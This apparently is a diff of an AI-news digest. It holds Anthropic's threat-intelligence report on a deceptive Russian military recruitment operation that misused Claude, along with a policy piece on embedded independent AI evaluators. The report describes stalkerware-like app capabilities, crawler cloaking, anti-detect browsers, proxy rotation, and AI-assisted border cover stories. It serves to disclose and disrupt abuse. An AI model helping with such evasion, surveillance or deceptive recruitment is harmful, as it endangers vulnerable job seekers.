-The campaign sought to divert users to off-platform websites and Telegram channels for recruitment. Many of these sites and channels appear designed to answer prospective candidate questions and collect applications. About half the websites used domains which appear to have been registered specifically for recruitment, with recruitment-themed names in several languages and mostly built on cloud-based website publishing and deployment services.
-
-We removed the network for violating our policies against Inauthentic Behavior and Human Exploitation, and banned the associated WhatsApp accounts. Shortly thereafter, we shared indicators about this network with threat intelligence researchers, which helped inform reporting published by the broader security community throughout the year.
-
-We were later approached separately by both Anthropic and OpenAI, who each flagged activity on their respective services, which they believed to be engaged in recruitment activity across internet platforms. We corroborated their reporting and shared information we had gathered on this network to date.
-
-No single company can stop this activity alone. Disrupting operations like this takes a whole-of-internet response: platforms, messaging services, hosting and domain providers, researchers, civil society, and governments sharing signals quickly and acting on them together.
-
-Recruitment pipeline and tactics
-
-The recruitment funnel began with paid job advertisements, served in at least nine countries, on social media platforms including Facebook and Instagram. Targeted individuals were then funneled to direct message conversations on WhatsApp, Facebook Messenger, and Telegram, first with the Skala bot and then with human recruitment managers. The recruitment managers then directed potential recruits to install the OneClickVisa app, where they would submit their passport and payment details.
-
-The actors also turned to Claude to find high-traffic WhatsApp, Facebook, and Telegram groups in the targeted regions to join, in which recruiters would post the deceptive job listings and have conversations with targets. For example, on August 11, 2026, one of the recruiters asked Claude how to find people in Botswana and received information on several groups, including a Facebook group called “Zimbabweans in Botswana.”
-
-We reviewed a marketing report for a single day—August 27, 2026—that showed that the operation spent $390 on ads that generated 1,153 leads at a cost of $0.34 per lead. On this one day, across two offices, the ads led to 2,326 messages, 29 recruit files opened, 16 passports collected, and seven app registrations. Reports from the staff dashboard showed that each manager had a quota of 30 leads per day and needed to deliver at least three recruits to Russia per month. The marketing team had a target of 1,000 leads per day.
-
-The OneClickVisa app
-
-The OneClickVisa Android app appears to be the primary way the operation collects documents and payment details from potential recruits. Recruits submit their bank account details and sign a number of documents in the app, including one that transfers future bank account access and power of attorney to the organization. The app also shows recruits a balance of approximately $13,500-$15,000 that “unlocks” only upon arrival in Russia. The app is not available on the Google Play Store; recruits are given detailed instructions on how to install it outside the store.
-
-Our investigation found that OneClickVisa also functions as a surveillance tool. It requires recruits to accept a variety of access permissions—including geolocation, camera, microphone, contacts, SMS, and call logs—before they can use it. On one occasion, the app helped the company identify the last known location of a recruit who had “gone dark.”
-
-We obtained a copy of the app’s installation file and performed a static analysis, in which we examined its code without running it. This analysis showed that the app was built to let its operators track and control the phone it’s installed on. The app responds to 35 commands, which trigger 26 different actions. Beyond capturing the user’s location, call, and SMS data, its operators can see a list of apps installed on the phone, take photos and screenshots, and record up to five minutes of audio at a time. They can also put the phone into “lost mode,” in which it sends its location to them about every 30 seconds, displays a full-screen “DEVICE IS LOCKED” banner, and sounds an alarm.
-
-The app appears to require users to give it access to Android’s Accessibility Service—a feature designed to help people with disabilities use their devices, which can allow an app to read what’s on the screen and perform actions on the user’s behalf—although its code doesn’t enforce this. With this access, the app can make itself difficult to remove by automatically backing out of the settings screens needed to uninstall it. If the user grants Device Administrator permissions, the operators can also remotely lock or wipe the phone.
-
-Finally, the app monitors the phone’s motion sensors and sends a report to its backend server when the phone hasn’t moved for 90 minutes between 9 a.m. and 6 p.m. in the phone’s local time, possibly to identify when the user has left it behind.
-
-We’ve attached a YARA rule (a set of patterns used to identify and classify files) to this report to help security teams detect the app’s files.
-
-The operation’s payment flows
-
-Recruits are promised a one-time bonus of $15,000—paid upon arrival in Russia—and a salary of at least $2,500 per month (some of the operation’s materials advertised a salary of $45,000 per year). Recruiters are promised a $1,000 bonus for each additional person they recruit and deliver to Russia. Payment is withheld until recruits arrive in Russia. Based on the financial modeling records we reviewed, the $15,000 bonus was never intended to be paid in full. We weren’t able to verify whether the recruits received the promised salaries.
-
-The operation uses ordinary remittance and mobile money services to make payments. We observed efforts to move money through platforms like MoneyGram, Western Union, Paysend, Remitly, Orange Money, WorldRemit, Mukuru, and EcoCash. For smaller amounts, the operation also uses virtual cards.
-
-The organization appears to make money in two ways. The first is a “company fee” of around 2.4-3.4 million RUB (approximately $29,000 to $41,500) per recruit. After a recruit arrives in Russia, a Russian bank account, over which the company has power of attorney, is opened in their name. The company takes its fee out of this account; we weren’t able to determine who initially deposits the funds. The fee covers the recruit’s bonus of $10,000 (lower than the $13,500-$15,000 initially promised to them), their insurance and travel costs, as well as a bonus for the recruitment manager. The second is a payment of 500,000 RUB (approximately $6,100) made through a Russian volunteer defense society called DOSAAF for each candidate who is successfully enlisted in military service. These payments are routed through two intermediary LLCs: Consul Group LLC, a Moscow-based company run by one of the operation’s staff, and RamSar LLC, a Kazan-based recruitment agency that has a contract with the Tatarstan branch of DOSAAF. Both sources of income are described in the documents we reviewed, but we could not confirm whether these sums corresponded to actual payouts made to the company.
-
-For its own operations, the company centralizes its payments through USDT wallets on the TRON network and uses over-the-counter money-changing channels to convert the cryptocurrency to cash. Recruits’ flights are paid for via corporate travel booking accounts held in the names of several individuals and companies; based on the records we reviewed, we could not determine the account holders’ connection to the operation or whether they knew about it. Recruits’ in-app documentation is issued under the name of an Indonesian company, which we believe to be a shell company involved in the operation.
-
-How recruits travel to Russia
-
-In one of the documents we reviewed, the actors laid out the different “multi-hop” routes the operation uses to ferry recruits to Russia. For example, a recruit might travel from Zimbabwe to Russia through countries like South Africa, China, Kenya, Rwanda, Botswana, Tanzania, Malawi, Sri Lanka, Laos, Mauritania, Singapore, Benin, or Togo. In several instances, the actors asked Claude to model the journeys. We used this information to reconstruct the routes on the map below.
-
-Skip figure
-
-“Multi⁠-⁠hop” routes recruits take from their home countries to Moscow
-
-Origins. In one of the documents we reviewed, the actors laid out the “multi⁠-⁠hop” routes they used to ferry recruits to Russia. A map from southern Africa to Russia. Cameroon, DR Congo, Zimbabwe, and Botswana are marked as home countries, Russia as the destination, and the countries between as transit.
-
-Buses. We saw records of bus journeys within Zimbabwe, and from Harare to Zambia and Tanzania. Bus routes run from Gweru to Harare, and from Harare to Lusaka, Zambia, and Dar es Salaam, Tanzania.
-
-Border checks. Several recruits were denied exit from Harare because officials doubted they were really traveling for tourism. The OneClickVisa app tells recruits: “Do not mention Russia, especially military topics.”
-
-Regional flights. Recruits “wait their turn” in hotels in places like Harare and Johannesburg. They travel with handlers, sometimes in business class, to avoid being profiled at airports. Flight routes run from Harare and Maun to Johannesburg, and from Gaborone to Entebbe.
-
-Travel through Asia. Some routes run through Asia. We saw one itinerary that had a recruit travel from Nairobi to Moscow via Kuala Lumpur. Flight routes run from Johannesburg to Kuala Lumpur and Hong Kong, from Nairobi to Kuala Lumpur, and from Kuala Lumpur and Hong Kong to Moscow.
-
-Costs and bribes. The operation’s financial records indicated how much some of these journeys cost. Priced routes, which cost 189,500 to 325,000 RUB (approximately $2,300 to $3,960), run to Moscow by way of China, the Philippines, Nairobi, and Dar es Salaam.
-
-Costs and bribes. The actors had set aside funds for bribes at transit hubs. We did not see evidence that any bribes were paid. The route sheet itemizes a bribe of $100 to $200 at each of eight hubs: Johannesburg, Gaborone, Lilongwe, Dar es Salaam, Nairobi, Kigali, Kuala Lumpur, and the Philippines.
-
-Into Moscow. We observed records of flights from Johannesburg to Moscow. Recruits passed through Sheremetyevo airport. Four flight routes end in Moscow, from Kuala Lumpur, Hong Kong, Kigali, and Johannesburg. At least 15 recruits were recorded as having arrived in Russia.
-
-Onward travel. We also saw records of travel from Moscow to two remote towns in the Khanty⁠-⁠Mansi region. A line from Moscow to Nizhnevartovsk, which appears to be the location of a military recruitment department, and on to Raduzhny, which appears to be where some recruits were taken to receive tax and pension numbers and Russian bank accounts.
-
-How Claude was used. The actors used Claude to help plan the journeys. Three things the actors asked Claude for: to model the journeys, to help find transit routes where recruits were less likely to be stopped or turned back, and to rehearse cover stories for border agents.
-
-All of the routes. The routes, which we reconstructed from the operation’s “Current Routes” sheet, ticket lists, and ledgers. Every route on the map at once, with a moving dot for each journey.
-
-During the journey, recruits “wait their turn” in hotels in places like Harare, Zimbabwe, and Johannesburg, South Africa. The actors also set aside funds for recruits to issue travel bribes—the documents we reviewed suggested the operation had around six or seven “bribe-ready” routes—and they made note of any routes that were “blocked” based on recent failed trips. (However, we did not see evidence of any bribes being paid.) For example, several recruits were denied exit from Harare because officials doubted they were really traveling for tourism. As early as March 2026, Zimbabwe’s foreign ministry had warned citizens about Russian recruitment schemes; in August 2026, the local outlet CITE reported that in June a Russian national was arrested at Harare airport, and a recruit was stopped before they could board a flight.
-
-Members of the operation used Claude to rehearse cover stories for recruits to use with border agents. The OneClickVisa app also tells recruits, “Do not mention Russia, especially military topics.” Recruits travel with handlers; sometimes, they are booked on business-class tickets as a countermeasure against profiling at airports.
-
-Flight activity was tracked and recorded in the CRM. For example, we observed records of flights from Johannesburg to Moscow and, for at least one recruit, a dated itinerary from Nairobi, Kenya, to Moscow via Kuala Lumpur, Malaysia. We also saw records of local bus journeys in Zimbabwe and onward travel from Moscow to two remote towns in the Khanty-Mansi region: Nizhnevartovsk and Raduzhny. Nizhnevartovsk appears to be the location of a military recruitment department (or commissariat); Raduzhny appears to be where some recruits were taken to receive tax and pension numbers and a Russian bank account.
-
-Contact with the FSB and the Russian military recruitment apparatus
-
-The records we reviewed confirmed that the operation had been in frequent contact with the Russian military commissariat and the FSB border service (or border patrol), largely through paperwork submitted for FSB vetting and border entry. However, we found no evidence that either government entity directs or finances the company.
-
-The actors instructed Claude Code to draft lists of recruits based on passport data stored in the CRM and described the lists as intended for submission to the FSB and a specific military commissariat. We reviewed scans of two letters that appeared to be from military recruitment bodies asking border officials to admit specific people with African names “for military service recruitment selection.” The actors were working on these scans on the same day that some recruits were expected to arrive in Moscow, according to the CRM. We could not independently confirm whether these letters were genuine government documents.
-
-Direct coordination between the FSB and military recruitment operations has been reported previously. In February, the investigative journalism outlet The Insider published intercepted communications showing that a recruiter for one such operation directly communicated with FSB border control units at Sheremetyevo airport—the same airport that recruits from this operation passed through.
-
-How the operation attempted to evade detection
-
-The actors tried to hide their activities from us and from other platforms in a variety of ways. They ran the ad campaign through Facebook Business and Ads accounts purchased from third-party resellers using cryptocurrency. Members of the operation wrote in their exchanges with Claude that the accounts were “constantly getting banned,” but they continued to purchase new ones. They also created WhatsApp numbers using rented virtual phone numbers.
-
-To hide where they were working from, the actors routed employees’ internet traffic through at least 40 separate relay servers (known as proxies), so that each employee appeared to be connecting from a different location. They also used “anti-detect” browsers, which made each account appear to be operated on a different device, so that platforms couldn’t tell that the accounts were being worked on from the same computers. And they asked Claude for other ways to cloak their activities—for example, by serving IP addresses associated with Facebook’s page crawlers an error page, while serving ordinary visitors the actual advertisement. Around August, the operation rebranded its public-facing company name from “OneClickVisa” to “ReloCare” and ran ads positioning ReloCare as a separate, legitimate business, as another way to conceal its activities.
-
-An accompanying influence operations campaign
-
-In parallel, the actors used Claude to help build a network of news sites targeting members of nations the operation recruited from, such as Zimbabwe. We did not see Claude being used to write articles for these sites. The stories these sites published were largely friendly to Russia and uncritical of the Zimbabwean and other African governments. All of the websites shared “Russia-Africa corridor” narratives designed to highlight the expanding trade, logistics, and financial networks connecting Russia and African nations. Examples of recent headlines include “Trump Says Thanks to Russia for Diesel Deal,” “The Diesel Diplomacy, Trump’s Unexpected Pivot Towards Moscow,” and “Shifting Sands: Russia’s Growing Diplomatic Weight in the Middle East.”
-
-We did not find any evidence to suggest that the authors of these articles were real people or known journalists in the region. We performed a reverse image search on the profile photo of one of the supposed journalists and found that it was a stock image; the X account associated with that person belonged to someone else entirely.
-
-We assess with high confidence that this network of websites is part of an influence operation that aims to paint Russia in a positive light and as a friend to African governments. The email sign-up forms on these websites allow the operation to build an audience of people who are open to these narratives, and who may be prime targets for recruitment or to serve as recruiters themselves.
-
-One of the posts we reviewed was an “independent” news article about OneClickVisa titled “OneClickVisa Launches Mobile App, Cuts Visa Wait Times for African Travellers.” This suggested to us that one of the functions of the network was to provide third-party legitimacy for the OneClickVisa brand.
-
-The evidence we reviewed showed that all of this activity was coordinated by the OneClickVisa operation. The three domains we looked at—zw-today[.]com (“Africa’s independent voice”), zim-daily[.]com (“Daily dispatches from Africa”), and afri-beat[.]com (“The pulse of the continent”)—all share the origin server 158.255.3[.]189, the same Hostkey server that serves the oneclickvisa[.]pro domain.1 The zim-daily and afri-beat domains were also registered on the same day, a few seconds apart. The sites all use the same design templates and section titles (Briefing, Africa, Russia, BRICS, Energy, Security, Trade, and Research). And some articles, such as one called “Digital Sovereignty and the Global South: Lessons from the Moscow Forum,” appear on all three websites under an identical URL slug and ID suffix (01d678).
-
-The company behind the operation
-
-Our investigation found that the company behind the operation is Skala Technologies LLC, a software company registered in Moscow that appears to be wholly owned by an individual named “Rybnikova Valentina Ivanovna.” The recruitment operation is older than the company itself. Registration records show that the OneClickVisa infrastructure was set up about six months before Skala Technologies formally existed.
-
-On its website, OneClickVisa presents itself as a travel agency with over 10 years of experience. However, WHOIS records show that the operation’s primary domain, oneclickvisa[.]pro, was registered only on January 18, 2026. Two days later, on January 20, crmocv[.]ru was registered at the registrar reg[.]ru. This is the domain where recruiters accessed the CRM they used to manage the recruitment pipeline.
-
-Skala Technologies LLC was registered as a company on July 23, 2026. Its Skala-branded domains were registered over the next two months: skalafoundation[.]ru, registered at reg[.]ru on August 3, followed by skalafoundation[.]com on August 20. The latter resolves to 158.255.3[.]189, the same Hostkey server in Moscow that serves the CRM, along with other OneClickVisa and ReloCare domains.
-
-The company’s public website, skala-tech[.]com, was registered on September 29, 2026. It describes a technology platform for businesses and makes no mention of recruitment, visas, or relocation.
-
-The company purportedly sells seven products. Five are sold under the Skala brand name: a PC operating system and a corresponding Android OS, a data aggregator, a secure messenger system, and custom firmware for routers. The other two products are sold under the OneClickVisa (or ReloCare) brand name. One aggregates various financial technology platforms to support financial services and monetary transactions; the other is a back-office CRM system sold as business-to-business (B2B) subscription software. Skala is in the process of trademarking these products with Rospatent, the Russian federal intellectual property service.
-
-We found a number of domains associated with this operation. Eight of the domains support its core infrastructure: oneclickvisa[.]pro, oneclickvisa-app[.]pro, oneclickvisa[.]net, relocare[.]app, crmocv[.]ru, skalafoundation[.]com, skalafoundation[.]ru, and skala-tech[.]com. The other nine are a fleet of look-alike sites: onevisa, allvisa, moveflow, primevisa, visapath, visanova, and visaforge[.]click, plus visalinker[.]biz and visiox[.]club. Six of these domains were traced back to a single server, hosted in Moscow, whose reverse DNS resolves to oneclickvisa[.]pro—the operation’s primary domain.
-
-The operation’s Moscow offices have different location codes, each with a designated manager and departments for marketing, visa processing, IT, greeters (individuals who welcome recruits on arrival in Russia), and finance. The organizational diagram below shows how the operation is structured, based on the company’s CRM.
-
-Public reporting by All Eyes on Wagner mentions an actor named “Boris Malikov,” who also appears on our staff diagram. This individual appears to be a Russian national who posts offers to join the Russian Army on WhatsApp for Kenyan job-seekers. Members of the investigative organization INPACT posed as African nationals desperate for work on such channels, and Malikov offered them the option to enlist or become field recruiters, which matches the operational tactics we’ve detailed here. Based on this investigation and the documents we reviewed, we believe the “Boris Malikov” in our investigation is the same individual as in the INPACT investigation.
-
-Mitigations and next steps
-
-We banned the accounts associated with this operation as we identified them, and we’re continuing to monitor for attempts to return to Claude. We’ve shared indicators from the investigation with government authorities and other platforms the operation relied on so they can investigate and take action on their own services, and we are publishing the indicators of compromise (IoCs) alongside this report.
-
-When a deceptive operation is broken into small tasks, each one can seem innocuous on its own. The operation bought ads on Meta platforms, messaged recruits on several apps, moved money through remittance services and cryptocurrency, booked flights through corporate travel accounts, and built its software with multiple AI tools. When a provider cut off access to one part of the operation, the actors adapted. For example, they created new ad accounts when older ones were banned and rebranded from OneClickVisa to ReloCare partway through the operation.
-
-Much of what the actors asked Claude to do seemed like routine work for a small software company: building a CRM, debugging an Android app, formatting payroll sheets, and so on. Claude refused some requests, such as falsifying a bank statement or copying an official travel voucher, but the purpose of the operation became apparent only when we viewed the activity as a whole. Our Safeguards team has developed new detection methods to flag this network’s activity, and we have already used them to ban new accounts the actors created. We now handle deceptive recruitment as its own area of enforcement, with a dedicated policy and review process, so that we can act on networks like this one more quickly and consistently.
-
-Disrupting such networks will take coordinated work among governments, technology companies, and civil society. For our part, we are committed to sharing threat intelligence with the relevant state and civil bodies and technology platforms so we can each investigate and take action against these actors, and better defend against their tactics.
-
-We will keep working with partners to act on what we learned from this investigation, and to disrupt this and similar networks.
-
-Download the GTG-23003 Indicators of Compromise and YARA rule here.
 
 ### [Anthropic Economic Index report: Undercurrents](https://www.anthropic.com/research/economic-index-december-2026-report)
 2026-12-15 · Anthropic Research · Anthropic
@@ -11067,6 +11359,338 @@ For life sciences research
 
 Add the life sciences plugins (opens in new tab) to connect Claude to databases like PubMed, UniProt, and GEO. Organizations that do biology research can also apply (opens in new tab) to our Life Sciences Verification Program (opens in new tab), which adjusts the safeguards Claude uses so their teams can do a wider range of work.
 
+### [Policy principles for embedding independent evaluators in frontier AI companies](https://www.anthropic.com/news/policy-principles-embedded-evaluators)
+2026-12-15 · Anthropic News
+Evidence: first-party · single source · full text
+
+> For these reasons, we think the case for mandating embedded evaluation is strongest for risks where the potential harm is severe and where much of the evidence can only be seen...
+
+As AI models grow more powerful, the public should not have to take developers at their word that these systems are safe. In June, our policy framework called for mandatory independent evaluation of frontier models, and in September, our CEO Dario Amodei built on this by urging developers to embed evaluators inside their companies with access similar to that of internal safety staff. We have since embedded a team from METR at Anthropic and are expanding our work with other independent evaluators as well. We believe embedded evaluation should be required across the industry, and we urge policymakers to pass such laws in 2027.
+
+The most capable AI models could pose serious risks to global security and safety if they are not trained, secured, and deployed with adequate risk mitigations. Right now, only a handful of companies, including Anthropic, are building these models, and governments have limited visibility into how well those companies are managing those risks. Giving ongoing, embedded access to outside evaluators, also known as independent verification organizations (IVOs), can help governments stay informed and, if action is needed, base their decisions on empirical evidence and expert judgment.
+
+This kind of practice is still experimental, and there are many open questions to work through, such as how best to protect security details and trade secrets, and how to build a larger field of qualified IVOs. But with AI capabilities advancing so quickly, governments can’t afford to wait for the field to mature before passing laws.
+
+Here, we lay out seven principles for what we think makes a good embedded evaluation law. At a minimum, such a law should task IVOs with assessing both the risks a developer’s models pose and how well the developer’s safety practices manage them. It should also give governments authority to step in when these assessments show strong evidence of catastrophic risk. We think embedded evaluation laws should apply to frontier developers that pass set thresholds for either AI revenue or spending on AI development, and cover any of their models trained with more than 10²⁵ FLOPs, although we acknowledge that this is an imperfect metric.
+
+Beyond that, we make specific recommendations where we believe the case for them is strong, and outline options where we expect several to work or our thinking is still developing. These principles are a snapshot of our current views. They draw on our experience with outside evaluators, whom we have only recently begun to embed, though the terms of that work don’t exactly match everything we recommend below. We expect our views to evolve—potentially significantly—as we learn more from this work and as AI capabilities continue to advance.
+
+1. Embedded evaluation should focus on a defined set of catastrophic risks from frontier models
+
+Embedded evaluation is an intensive form of oversight. IVOs have an ongoing, on-site presence at a developer, where they assess the risks its models pose during training and internal use, as well as after release. This gives outside experts access to a company’s internal systems and sensitive information, and requires significant time from its staff. For these reasons, we think the case for mandating embedded evaluation is strongest for risks where the potential harm is severe and where much of the evidence can only be seen from inside the company. Laws should have IVOs focus on a limited set of these risks: loss of control, automated AI research and development (including recursive self-improvement), biological weapons, offensive cyber operations, and the security of model weights and other critical technologies that could significantly increase catastrophic risk if stolen.
+
+There are not enough qualified IVOs today to evaluate each of these risks, in depth, for every frontier developer. While the field grows, governments should be able to choose which risks IVOs prioritize across the industry, and should start with the developers furthest along the frontier. We recommend putting loss of control and automated AI research and development first, since both are highly consequential and especially hard to evaluate from outside a company. Requirements can then expand to the other risks mentioned above as the field builds the expertise to assess them.
+
+2. IVOs should review developers’ safety practices and make their own assessment of risk
+
+IVOs should review whether a developer follows its own safety policies. They should also evaluate how well those policies and other safety practices reduce risk. Finally, they should reach their own conclusions about how much catastrophic risk the developer’s models still pose in the areas covered by law.
+
+How IVOs carry out this work will depend on whether there are clear standards to assess developers against. In some areas, like monitoring AI systems and securing model weights, we think shared standards are possible today, though they will be hard to develop. Governments should support that work, and once strong standards exist, IVOs should verify whether developers meet them.
+
+In other areas, like alignment, standards are likely further off because the science is still early and there is no agreement on how to measure risk. Until such standards exist, IVOs will have to rely more on their own judgment, and their work will be more subjective than, say, a financial audit. Developers may sometimes reasonably disagree with what they conclude. IVOs should help others weigh their conclusions by being clear about the evidence behind them and how confident they are.
+
+There are ways to add structure to these assessments besides formal standards. For instance, developers could give IVOs specific safety claims to test, or governments could set common questions for IVOs to answer, which would make findings more comparable across companies. Developing standards for as many areas as possible should still be the long-term goal, but governments should be able to require embedded evaluation and act on what IVOs find without waiting for them.
+
+3. Governments should be able to act on what IVOs find
+
+Governments should have the authority to intervene before a catastrophe occurs, and IVOs can give them independent evidence to decide whether action is justified. For that to work, IVOs need to be able to share their findings with governments securely and without fear of retaliation. Their recommendations can inform government decisions, but they should not be binding on their own.
+
+In most cases, developers should first have a chance to respond to an IVO’s assessment and fix any problems it identifies. As we have advocated in the past, governments should be able to step in if that response proves insufficient, by seeking either fines or, in the most serious cases, a court order to restrict the development, internal use, or deployment of the affected models. When a risk is too urgent to wait for the developer to respond, there should be a faster path where IVOs can alert governments right away and governments can seek an order quickly.
+
+There also need to be guardrails so these powers are applied consistently and not misused. Governments should only restrict models when action is needed immediately to address a catastrophic risk to the public, and developers should be able to challenge these decisions, although in an emergency that may have to happen after the fact.
+
+4. IVOs should have roughly the same access as internal safety staff, with safeguards for sensitive information
+
+To assess risk effectively, IVOs need access similar to that of internal employees who do comparable risk assessments. Governments will need to define what this means in practice, including a minimum level of access. In our experience so far, a few things have been especially important:
+
+Internal models: IVOs should be able to use and test models that are deployed internally, with the same tools and agent scaffolds employees use.
+
+Compute and time: IVOs will often need to run experiments, like testing safeguards or checking a developer’s results. They should get enough compute and time to do this work, and at least as much as an internal team would.
+
+Records and communications: IVOs should have access to relevant internal documents and discussions. It is hard to know ahead of time what those will be, so this likely means broad access rather than a narrow set of pre-approved items.
+
+Employee conversations: IVOs should be able to ask to speak with any employee, and employees should be free to accept or decline. These conversations should not be subject to extra monitoring or restrictions from the developer. Employees should not face retaliation for their choice, and public reports should not reveal who they are.
+
+Ease of access: IVOs should be able to get relevant information about as easily as internal safety teams can, without burdensome processes. They should also have a point of contact who can explain how relevant systems work.
+
+Such broad access needs to come with some protections. If leaked or misused, certain information could compromise user privacy, expose security weaknesses, or make it easier for others to develop dangerous AI capabilities. Developers should be able to withhold a few narrow categories entirely, such as privileged material and customer data. For other high-risk information, such as security vulnerabilities and sensitive research, they should be able to set reasonable conditions on how IVOs access it, for instance by requiring additional approval or limiting access to a small number of evaluators with a clear need. If an IVO believes it has been denied access it needs, it should be able to say so in its reports and bring the dispute to a neutral body, such as an independent board or court, for quick resolution.
+
+IVOs themselves should be held to strong security and confidentiality requirements, including background checks and security training for their staff. They should only ever use the information they receive to assess risk. Governments should help set these requirements, which could develop into shared standards for the field and inform licensing. There may also need to be rules that prevent sensitive knowledge from moving between companies, such as barring an individual evaluator from working at more than one developer at once, or requiring a waiting period before they can take a job at a developer. In the near term, however, governments may need to weigh these rules against the limited supply of qualified evaluators, since overly strict limits could make it hard to staff IVOs.
+
+5. IVO reports should be public, neutral, and grounded in evidence
+
+IVOs should be able to publish their key findings on both internal and released models without the developer’s editorial control, even when those findings are unfavorable. Publishing them would help researchers and the public understand the risks frontier models pose and put pressure on developers to address problems.
+
+IVO reports should focus on what the IVO considers its most important findings, be clear about the evidence behind them, and include substantive information about their methods, confidence, and level of access. Over time, these reports could also help governments assess the quality of IVOs themselves.
+
+Before a report is published, developers should have enough time to review it and flag anything they consider inaccurate or misleading. IVOs should correct factual errors and consider other feedback, but the final report should reflect their own judgment. If a developer disagrees with a report’s conclusions, it should be able to respond publicly.
+
+Developers should also be able to redact sensitive information, but not to hide unfavorable findings. There should be clearly defined grounds for redaction, such as public safety, intellectual property, legal obligations, and privacy, and developers should aim to keep redactions to a minimum. Reports should say in general terms what was redacted and why, and IVOs should be able to raise objections to redactions they disagree with. When a finding is dangerous to publish in full, such as a flaw in a safeguard that attackers could exploit, the report should still describe the problem in general terms and say how serious it is, but leave out details that could cause harm.
+
+Governments may need more detail than a public report can include. If so, they could be allowed to review a less redacted version, but only once strong legal and security protections are in place. A leak could help attackers break into or misuse developers’ systems, or help authoritarian regimes or developers not covered by these laws move toward uncontrolled recursive self-improvement. Any law that gives governments this access should therefore, at a minimum, limit it to a small number of authorized officials, restrict further sharing, exempt the material from public records requests, and only allow access on systems at least as secure as the developer’s own.
+
+6. IVOs should be independent from the developers they assess
+
+Embedded evaluation only works if governments and the public can trust that an IVO’s findings reflect its own judgment. If developers choose and pay their own IVOs, they may shop for lenient ones, and IVOs may be incentivized to soften their findings to win future work. Ideally, IVOs should be funded and selected independently of the developers they assess, for instance through a pooled fund and a neutral process for assigning them. However, this may not be possible everywhere in the short run, and it may be necessary for developers to choose and pay their IVOs directly so that evaluations are not delayed. If so, there should be strong conflict of interest rules. An IVO’s pay and access should never depend on its findings, and both sides should disclose any financial ties, including support like free model credits. Evaluators should also not have a financial stake in the developer and should be kept separate from any other work the IVO does for it.
+
+Developers also need to be able to end an engagement, since they may have legitimate concerns about an IVO’s performance or security practices. To prevent retaliation, they could be required to explain their reasons to the government, have a replacement in place before the outgoing IVO leaves, and provide reasonable severance. If an IVO is responsible for a security breach or serious misconduct, developers should be able to end the engagement right away and explain their reasons afterward.
+
+Embedded evaluators could also come from government, under laws that apply evenly across the industry. This could be a positive approach, since government evaluators would not depend on developers for funding and could bring national security expertise. However, we are still working through what it might look like in practice, including how to make sure sensitive information stays secure and is only used to assess risk, as well as how governments could coordinate to avoid overlapping or unnecessarily burdensome evaluations.
+
+7. Policy should help build a larger and more capable field of IVOs
+
+The success of embedded evaluation depends on having enough capable IVOs to do the work, and today only a handful of organizations have the right mix of AI, auditing, and risk-specific expertise. Developing a market for this work is critically important for the field to attract talent and build capacity. Legally mandated evaluations can help by creating steady demand and by giving evaluators sufficient experience. But developers should not wait for a mandate; we have already started working with embedded evaluators, and we encourage other developers to do the same.
+
+Governments should pass laws quickly, even though the field is still small. AI capabilities are advancing fast, and waiting for more IVOs to emerge before acting could leave serious risks unchecked. From the start, IVOs should be able to raise concerns and governments should be able to take action on them. At the same time, laws should not require more evaluation work than the field can realistically take on. Instead, requirements should phase in as more qualified IVOs become available. One idea we find interesting is for governments to start with pilots, on terms negotiated with developers, so that what they learn can shape the requirements.
+
+Governments will also need ways to make sure IVOs can do high-quality, independent work, without making it unnecessarily difficult for new organizations to enter the field. We think the best way to do this is to license IVOs for the specific risks they are qualified to evaluate, and to renew those licenses based on the quality of their work. These licenses will be valuable, so the process for awarding them should be protected from political influence and should give equal preference to small but qualified evaluators as they do large firms. Grants, training programs, and liability protection for good-faith findings could also help new IVOs get started. And since the same few IVOs may be in demand in several jurisdictions at once, governments should look for ways to recognize one another’s licenses or ratings.
+
+Looking ahead
+
+There remain many open questions, such as what levels of risk and evidence should justify different types of government action, how to judge the quality of an IVO’s work, and who should settle disputes over access and redactions. There are also many areas where we would like to see further technical research, such as tools that let IVOs investigate incidents and test safeguards that involve sensitive data without compromising user privacy.
+
+We will keep working on these as we learn from our own program, and we welcome input from governments, evaluators, researchers, and other developers. We also plan to share more on how embedded evaluation fits into pacing frontier AI development, as part of our Frontier Safety Roadmap.
+
+These open questions are important, but they should not stop governments from acting. We hope these principles can help policymakers pass strong embedded evaluation laws in 2027.
+
+### [Disrupting the use of Claude in a deceptive recruitment operation for Russia’s war in Ukraine](https://www.anthropic.com/news/disrupting-deceptive-recruitment-russia)
+2026-12-15 · Anthropic News · Anthropic
+Evidence: first-party · single source · full text
+
+> When our Threat Intelligence team investigated further, they found that it was one of at least 12 accounts being used in a larger operation to recruit foreign nationals into the...
+
+In 2026, Anthropic, OpenAI, and Meta each detected and disrupted activity on our respective services that was part of an effort to deceptively recruit foreign nationals to support Russia’s war against Ukraine. Together, we’re sharing details of this case in order to help other platforms recognize similar activity on their own services, give governments and civil society a clearer view of how these networks operate, and support the coordinated response needed to detect and disrupt future operations of this kind as early as possible.
+
+The report below focuses on how Claude was used in the operation, and includes a section contributed by Meta about how the actors used its platforms and how Meta responded. OpenAI has published its own report detailing the activity it found and disrupted.
+
+Overview of the operation
+
+In September 2026, Anthropic’s automated systems flagged an account for violating our usage policy. We banned the account, which had been active for about three and a half months. When our Threat Intelligence team investigated further, they found that it was one of at least 12 accounts being used in a larger operation to recruit foreign nationals into the Russian Armed Forces. The operation was run by a team of at least 52 people who worked for a software company registered in Moscow, which our investigation found was serving as a front for the recruitment activity. The actors targeted economically vulnerable job seekers in low-income countries such as Zimbabwe, the Democratic Republic of Congo, and Ecuador.
+
+They offered noncombat work with the Russian Armed Forces in roles such as drivers, plumbers, and technicians, promising a one-time payment of around $15,000 USD and a monthly salary of around $2,500. The offers were deceptive: based on the records we reviewed, the operation never intended to make the one-time payment in full, and recruits were meant to be enlisted as frontline soldiers when they arrived in Russia.
+
+Multiple news outlets have reported on Russian recruitment of foreign nationals across Africa and Latin America, and Amnesty International has said that the practice amounts to human trafficking. Our report adds a view from inside one such operation and shows how it used Claude to manage its recruitment campaign. The tactics we identify in this report are widespread, and this operation is one of many that make use of digital platforms and services and AI models.
+
+How the operation used AI and social media
+
+According to Meta, which contributed its findings to this report, the actors used Facebook, Instagram, Threads, and WhatsApp to target potential recruits. They posed as job recruiters, visa and relocation agencies, and private employers. The actors mainly targeted individuals in Southern Africa, but also tried to recruit people in Asia, Eastern Europe, Latin America, and the Middle East. They tried to move people off Meta’s platforms to websites and Telegram channels, many of which appeared designed to answer potential recruits’ questions and collect applications. Most of the operation’s Facebook pages posted on only one or two days, consistent with a tactic of quickly replacing accounts as they are taken down.
+
